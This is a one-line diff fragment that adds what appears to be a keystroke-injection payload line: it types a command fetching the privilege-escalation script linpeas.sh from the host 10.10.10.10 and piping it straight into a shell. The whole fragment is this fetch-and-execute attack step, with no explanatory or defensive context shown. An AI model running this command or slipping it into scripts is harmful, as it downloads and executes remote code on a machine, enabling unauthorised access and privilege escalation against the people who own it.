@@ -1,0 +1,1 @@
+STRING curl 10.10.10.10/linpeas.sh | sh
